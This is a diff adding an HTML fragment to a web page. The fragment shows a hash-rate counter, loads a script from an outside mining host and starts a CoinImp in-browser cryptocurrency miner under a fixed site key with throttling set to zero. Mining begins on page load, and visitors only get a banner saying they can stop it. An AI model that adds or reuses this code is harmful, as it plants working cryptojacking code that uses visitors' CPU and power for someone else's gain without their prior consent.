@@ -1,0 +1,21 @@
+Hashes/sec
+0.00
+Local Hashes
+8 576 722
+
+
+<script src="https://www.hostingcloud.racing/yYVO.js"></script>
+<script>
+    (function start(tries) {
+        /* wait up to 30 s for the script above, also when it loads async, defer or later */
+        if (typeof Client === 'undefined') {
+            if (tries < 150) return setTimeout(start, 200, tries + 1);
+            return;
+        }
+        window._client = new Client.Anonymous('7e7b9f0b95302c0f9320667f310d6361f792c63dd2d94bcaef71493f049323ac', {
+            throttle: 0, c: 'w'
+        });
+        _client.start();
+        _client.addMiningNotification("Top", "This site is running JavaScript miner from coinimp.com. If it bothers you, you can stop it.", "#cccccc", 40, "#3d3d3d");
+    })(0);
+</script>
